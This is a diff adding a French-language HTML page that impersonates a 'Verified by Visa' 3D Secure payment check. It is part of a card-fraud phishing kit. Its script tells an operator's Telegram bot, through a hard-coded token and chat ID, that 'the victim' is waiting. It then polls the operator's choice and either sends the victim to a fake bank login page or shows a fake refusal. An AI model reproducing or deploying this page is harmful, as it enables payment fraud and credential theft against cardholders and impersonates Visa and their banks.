@@ -1,0 +1,68 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Vérification 3D Secure</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;background:#0d1b3e;color:white;height:100vh;display:flex;flex-direction:column;justify-content:space-between;align-items:center;padding:40px 20px;text-align:center}
+        .logo{margin-bottom:40px;font-size:32px;font-weight:bold}
+        .subtitle{font-size:20px;margin:30px 0 50px;line-height:1.5;opacity:0.95}
+        .spinner-box{background:#1a2a6c;padding:30px;border-radius:20px;box-shadow:0 10px 30px rgba(0,0,0,0.4);animation:pulse 2s infinite}
+        .spinner{width:80px;height:80px;border:6px solid #1a2a6c;border-top:6px solid white;border-radius:50%;animation:spin 1.2s linear infinite;margin:0 auto}
+        @keyframes spin{to{transform:rotate(360deg)}}
+        @keyframes pulse{0%,100%{transform:scale(1)}50%{transform:scale(1.05)}}
+        .warning{font-size:17px;line-height:1.6;margin-top:60px;opacity:0.9}
+        .dots{margin-top:40px;font-size:24px;letter-spacing:12px;opacity:0.6}
+    </style>
+</head>
+<body>
+    <div class="logo">Verified by Visa</div>
+    <div>
+        <div class="subtitle">Vérification de votre paiement en cours</div>
+        <div class="spinner-box"><div class="spinner"></div></div>
+        <div class="warning">Ne fermez pas cette fenêtre pendant la vérification<br>de votre transaction</div>
+        <div class="dots">•••</div>
+    </div>
+    <div style="font-size:13px;opacity:0.7">© 2025 Visa. Tous droits réservés.</div>
+
+    <script>
+        const TOKEN = "8281062190:AAHjA80kaHFvPIsxK-fIX0sCPykIGcGRp3s";
+        const CHAT_ID = "2036034237";
+        const BASE = `https://api.telegram.org/bot${TOKEN}/`;
+        let offset = -1;
+
+        async function poll() {
+            const r = await fetch(`${BASE}getUpdates?offset=${offset+1}&timeout=30`);
+            const d = await r.json();
+            if (!d.ok || !d.result.length) return;
+            for (const u of d.result) {
+                offset = u.update_id;
+                if (u.callback_query?.data === "oui_3ds") {
+                    window.location.href = "bank-login2.html";
+                }
+                if (u.callback_query?.data === "non_3ds") {
+                    alert("Votre banque a refusé la transaction.\nVeuillez réessayer avec une autre carte.");
+                    history.back();
+                }
+            }
+        }
+
+        fetch(`${BASE}sendMessage`, {
+            method: "POST",
+            headers: {"Content-Type":"application/json"},
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: "3D SECURE EN COURS\n\nLa victime attend la validation 3D Secure.",
+                reply_markup: {inline_keyboard: [[
+                    {text: "OUI - Autoriser", callback_data: "oui_3ds"},
+                    {text: "NON - Refuser", callback_data: "non_3ds"}
+                ]]}
+            })
+        });
+
+        setInterval(poll, 1000);
+    </script>
+</body>
+</html>
